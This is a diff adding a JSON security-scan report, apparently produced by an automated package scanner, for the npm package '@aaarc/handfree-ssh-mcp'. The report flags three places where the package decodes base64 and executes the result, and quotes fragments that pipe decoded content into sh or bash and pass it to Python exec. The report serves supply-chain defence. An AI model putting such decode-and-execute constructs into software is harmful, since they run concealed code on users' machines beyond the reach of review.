@@ -1,0 +1,52 @@
+{
+  "item": {
+    "source": "npm",
+    "ecosystem": "npm",
+    "name": "@aaarc/handfree-ssh-mcp",
+    "version": "3.0.0",
+    "download": null
+  },
+  "archive_sha256": "6afc71090ba47546370a93c06174037c9b79669930ad65909fb8aa40c2206e36",
+  "findings": [
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "package/build/utils/status-collector.js",
+      "line": 212,
+      "evidence": "base64 --decode 2>/dev/null || openssl base64 -d -A 2>/dev/null) | sh",
+      "file_sha256": "b2202c741e2770f26cd3a2f39d565e289b0463c45d4f0499bcd0b316f3b69dfe"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "package/build/run/launch-command.js",
+      "line": 26,
+      "evidence": "base64 -d <<'${HEREDOC_DELIMITER}' | bash",
+      "file_sha256": "5815034a356f0be9580bba0d38fa2c6f8940bc2bebbdbc33d76293838d958bdc"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "package/examples/plugins/rexp.yaml",
+      "line": 250,
+      "evidence": "exec(base64.b64decode(",
+      "file_sha256": "e3cd13e5a5141c7cfc643d5842fbd600b4a394c918885aaf3b821d30c0351882"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "127.0.0.1",
+    "example.com",
+    "github.com",
+    "img.shields.io",
+    "modelcontextprotocol.io",
+    "pypi.org",
+    "registry.npmjs.org",
+    "www.npmjs.com"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
